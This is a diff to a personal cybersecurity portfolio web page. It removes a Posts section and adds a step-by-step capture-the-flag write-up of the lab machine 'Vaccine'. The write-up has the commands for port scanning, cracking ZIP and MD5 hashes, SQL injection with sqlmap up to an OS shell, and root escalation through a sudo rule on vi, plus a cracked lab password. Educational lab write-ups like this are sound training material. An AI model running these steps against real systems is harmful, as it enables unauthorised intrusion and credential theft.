@@ -180,7 +180,7 @@
     @keyframes fadeIn { to { opacity: 1; } }
 
     /* ---------- STATS ---------- */
-    .stats { display: grid; grid-template-columns: repeat(4, 1fr); gap: 16px; margin-top: -40px; position: relative; z-index: 2; }
+    .stats { display: grid; grid-template-columns: repeat(3, 1fr); gap: 16px; margin-top: -40px; position: relative; z-index: 2; }
     .stat {
       background: var(--card); border: 1px solid var(--border); border-radius: var(--radius);
       padding: 22px; text-align: center; backdrop-filter: blur(10px);
@@ -438,7 +438,7 @@
   <!-- =====================================================================
        HOW TO USE THIS FILE
        - Edit CONFIG for your name, roles, bio, skills, certifications and contact.
-       - Add CTF writeups to CTFS, posts to POSTS, and projects to PROJECTS.
+       - Add CTF writeups to CTFS and tools/projects to PROJECTS.
        - Each entry can include a "content" list of blocks:
            { type: "h",    text: "Heading" }
            { type: "p",    text: "Paragraph" }
@@ -506,55 +506,81 @@
         date: "2026-01-15",
         difficulty: "Easy",
         tags: ["Web", "SQLi", "PrivEsc"],
-        summary: "Vaccine is a very easy Linux machine that emphasizes enumeration and password cracking. Anonymous FTP access exposes a password-protected backup archive which can be cracked to recover web application credentials. These credentials grant access to a PHP application vulnerable to SQL injection which leads to command execution and an initial shell as the postgres user. Finally, privilege escalation can be achieved by abusing misconfigured sudo permissions on vi.",
-        image: "",            // e.g. "img/ctf-sample.png"
+        summary: "Full technical walkthrough of Vaccine: anonymous FTP, a cracked ZIP archive, hash cracking, SQL injection in a PHP dashboard, a shell as postgres, and root through a misconfigured sudo rule on vi.",
+        image: "img/vaccine-cover.png",            // your screenshot for the card
         links: { repo: "", writeup: "" },
         content: [
-          { type: "h", text: "Enumeration" },
-          { type: "p", text: "Start with a full port scan, then enumerate the services you find." },
-          { type: "code", text: "nmap -sC -sV -p- 10.10.10.10" },
-          { type: "list", items: ["Port 80: web application", "Port 22: SSH"] },
-          { type: "h", text: "Foothold" },
-          { type: "p", text: "Explain how you got the initial access and which vulnerability you exploited." },
-          { type: "h", text: "Privilege escalation" },
-          { type: "p", text: "Explain how you moved from the low-privilege user to root." },
-          { type: "h", text: "Lessons learned" },
-          { type: "p", text: "What you took away from this box." }
+          { type: "h", text: "1. Enumeration" },
+          { type: "p", text: "The first step is a full TCP scan with default scripts and version detection to map the attack surface." },
+          { type: "code", text: "nmap -sC -sV -p- 10.10.10.46" },
+          { type: "list", items: [
+            "21/tcp: vsftpd 3.0.3, with anonymous login allowed",
+            "22/tcp: OpenSSH 8.0p1",
+            "80/tcp: Apache httpd 2.4.41, serving a MegaCorp login page"
+          ]},
+          { type: "img", src: "img/vaccine-01-nmap.png", alt: "Nmap scan results" },
+
+          { type: "h", text: "2. Anonymous FTP and the backup archive" },
+          { type: "p", text: "Anonymous login on FTP is enabled, so I connected and listed the directory. It contains a password-protected backup.zip, which I downloaded to my machine." },
+          { type: "code", text: "ftp 10.10.10.46\nName: anonymous\nftp> ls\nftp> get backup.zip" },
+
+          { type: "h", text: "3. Cracking the ZIP password" },
+          { type: "p", text: "I extracted the hash with zip2john and cracked it offline with John the Ripper against rockyou.txt." },
+          { type: "code", text: "zip2john backup.zip > zip.hash\njohn --wordlist=/usr/share/wordlists/rockyou.txt zip.hash\njohn --show zip.hash" },
+          { type: "p", text: "The archive password cracks quickly. Once unzipped, it contains the source of the web application." },
+
+          { type: "h", text: "4. Source review and hash cracking" },
+          { type: "p", text: "Reviewing the PHP source reveals a hard-coded admin account with an unsalted MD5 hash. I cracked it with hashcat in MD5 mode." },
+          { type: "code", text: "hashcat -m 0 2cb42f8734ea607eefed3b70af13bbd3 rockyou.txt\n# recovered: admin : qwerty789" },
+          { type: "img", src: "img/vaccine-02-source.png", alt: "Credentials found in the PHP source" },
+
+          { type: "h", text: "5. Authenticated access and SQL injection" },
+          { type: "p", text: "The credentials work on the login form and land on dashboard.php, which has a search box. Passing a single quote to the search parameter produces a database error, so the input is not sanitized. I used sqlmap with the authenticated session cookie to confirm the injection and check the backend." },
+          { type: "code", text: "sqlmap -u 'http://10.10.10.46/dashboard.php?search=test' --cookie='PHPSESSID=<your-session>' --dbms=postgresql --batch" },
+          { type: "img", src: "img/vaccine-03-sqli.png", alt: "sqlmap confirming the injection" },
+
+          { type: "h", text: "6. Command execution and initial shell" },
+          { type: "p", text: "Since the database user can run system commands through PostgreSQL, sqlmap can open an OS shell. From there I started a reverse shell and upgraded it to a fully interactive TTY, which lands me as the postgres user." },
+          { type: "code", text: "sqlmap -u 'http://10.10.10.46/dashboard.php?search=test' --cookie='PHPSESSID=<your-session>' --dbms=postgresql --os-shell\n\n# inside the shell, upgrade to a TTY\npython3 -c 'import pty; pty.spawn(\"/bin/bash\")'" },
+
+          { type: "h", text: "7. Privilege escalation via sudo on vi" },
+          { type: "p", text: "Checking sudo rights shows that the postgres user can run vi as root on a configuration file without a password. Because vi can spawn a shell, editing that file lets me escape to a root shell." },
+          { type: "code", text: "sudo -l\n# (ALL) NOPASSWD: /bin/vi /etc/postgresql/11/main/pg_hba.conf\n\nsudo /bin/vi /etc/postgresql/11/main/pg_hba.conf\n# inside vi:\n:set shell=/bin/sh\n:shell\n\n# root shell\nwhoami\nroot" },
+          { type: "img", src: "img/vaccine-04-root.png", alt: "Root shell and flag" },
+
+          { type: "h", text: "Key takeaways" },
+          { type: "list", items: [
+            "Anonymous FTP and backup files often expose far more than they should.",
+            "Hard-coded credentials and unsalted hashes in source code are a serious risk.",
+            "Reviewing sudo rules with sudo -l is always one of the first checks after a shell.",
+            "Any binary that can spawn a shell (vi, less, nano, etc.) becomes an escalation path if granted via sudo."
+          ]}
         ]
       }
     ];
 
-    /* Posts: notes, comments, thoughts, study logs */
-    const POSTS = [
-      {
-        title: "My study plan for the CPTS",
-        date: "2026-02-01",
-        tags: ["Study", "Certification"],
-        summary: "How I structured my preparation, which resources I used and what I would do differently.",
-        content: [
-          { type: "p", text: "Write the full post here. Paragraphs, lists, code and images all work." },
-          { type: "list", items: ["Resource 1", "Resource 2", "Resource 3"] }
-        ]
-      }
-    ];
-
-    /* Projects: tools, labs, scripts and anything you built */
+    /* Projects: tools, scripts and everything published on GitHub */
     const PROJECTS = [
       {
-        title: "Project name",
+        title: "GitHub: tools & scripts",
         date: "2026-03-01",
-        tags: ["Python", "Automation"],
-        summary: "What it does and why you built it.",
-        image: "",
-        links: { repo: "https://github.com/your-user/your-repo", demo: "" },
+        tags: ["Python", "Bash", "Automation"],
+        summary: "My public repositories: security tooling, automation scripts and lab notes.",
+        image: "img/github-cover.png",
+        links: { repo: "https://github.com/Doseuser", demo: "" },
         content: [
-          { type: "p", text: "Describe the project in more detail here." }
+          { type: "p", text: "All of my public work lives on GitHub: tools, scripts and lab material I use during assessments and CTFs." },
+          { type: "list", items: [
+            "Browse all repositories at github.com/Doseuser",
+            "Each repository includes a README with usage instructions",
+            "Pull requests and issues are welcome"
+          ]},
+          { type: "p", text: "Profile: https://github.com/Doseuser" }
         ]
       }
     ];
 
     CTFS.sort((a, b) => b.date.localeCompare(a.date));
-    POSTS.sort((a, b) => b.date.localeCompare(a.date));
     PROJECTS.sort((a, b) => b.date.localeCompare(a.date));
   </script>
 
@@ -567,7 +593,6 @@
         <li><a href="#about">About</a></li>
         <li><a href="#certifications">Certs</a></li>
         <li><a href="#ctfs">CTFs</a></li>
-        <li><a href="#posts">Posts</a></li>
         <li><a href="#projects">Projects</a></li>
         <li><a href="#contact">Contact</a></li>
       </ul>
@@ -601,8 +626,7 @@
     <div class="stats">
       <div class="stat reveal"><b data-count="0" id="count-certs">0</b><span>Certifications</span></div>
       <div class="stat reveal d1"><b data-count="0" id="count-ctfs">0</b><span>CTF writeups</span></div>
-      <div class="stat reveal d2"><b data-count="0" id="count-posts">0</b><span>Posts</span></div>
-      <div class="stat reveal d3"><b data-count="0" id="count-projects">0</b><span>Projects</span></div>
+      <div class="stat reveal d2"><b data-count="0" id="count-projects">0</b><span>Projects</span></div>
     </div>
   </div>
 
@@ -646,18 +670,6 @@
       </div>
       <div class="filters" id="ctf-filters"></div>
       <div class="grid" id="ctfs-grid"></div>
-    </div>
-  </section>
-
-  <!-- POSTS -->
-  <section id="posts">
-    <div class="container">
-      <div class="section-head reveal">
-        <div class="num">04 / Posts</div>
-        <h2 class="title">Notes &amp; thoughts</h2>
-        <p class="subtitle">Study logs, lessons learned and things I want to share.</p>
-      </div>
-      <div class="post-list" id="posts-list"></div>
     </div>
   </section>
 
@@ -799,8 +811,6 @@
       observeReveals(grid);
     }
 
-    ["ctfs", "projects"].forEach(k => { buildFilters(k); renderCards(k); });
-
     document.addEventListener("click", (ev) => {
       const chip = ev.target.closest(".chip");
       if (chip) {
@@ -812,20 +822,7 @@
       }
       const card = ev.target.closest(".card");
       if (card) openEntry(card.dataset.kind, Number(card.dataset.idx));
-      const post = ev.target.closest(".post-item");
-      if (post) openEntry("posts", Number(post.dataset.idx));
     });
-
-    // ---------- Posts ----------
-    $("posts-list").innerHTML = POSTS.length
-      ? POSTS.map((p, i) => `
-          <button class="post-item reveal d${Math.min(i % 3, 2)}" data-idx="${i}">
-            <div class="meta">${esc(p.date)}${p.tags && p.tags.length ? " · " + p.tags.map(esc).join(", ") : ""}</div>
-            <h3>${esc(p.title)}</h3>
-            <p>${esc(p.summary)}</p>
-          </button>`).join("")
-      : `<div class="empty">// no posts yet</div>`;
-    observeReveals($("posts-list"));
 
     // ---------- Contact ----------
     const c = CONFIG.contact;
@@ -842,7 +839,6 @@
     const counts = {
       "count-certs": CONFIG.certifications.length,
       "count-ctfs": CTFS.length,
-      "count-posts": POSTS.length,
       "count-projects": PROJECTS.length
     };
     function countUp(el, target) {
@@ -874,6 +870,9 @@
       root.querySelectorAll(".reveal:not(.in)").forEach(el => revealIO.observe(el));
     }
     observeReveals(document);
+
+    // Build filters and cards only after the reveal observer exists
+    ["ctfs", "projects"].forEach(k => { buildFilters(k); renderCards(k); });
 
     // ---------- Nav: active section, progress bar, back to top ----------
     const links = [...document.querySelectorAll("#menu a")];
@@ -914,7 +913,7 @@
       }).join("");
     }
 
-    const SOURCE_ALL = { ctfs: CTFS, posts: POSTS, projects: PROJECTS };
+    const SOURCE_ALL = { ctfs: CTFS, projects: PROJECTS };
 
     function openEntry(kind, index) {
       const e = SOURCE_ALL[kind][index];
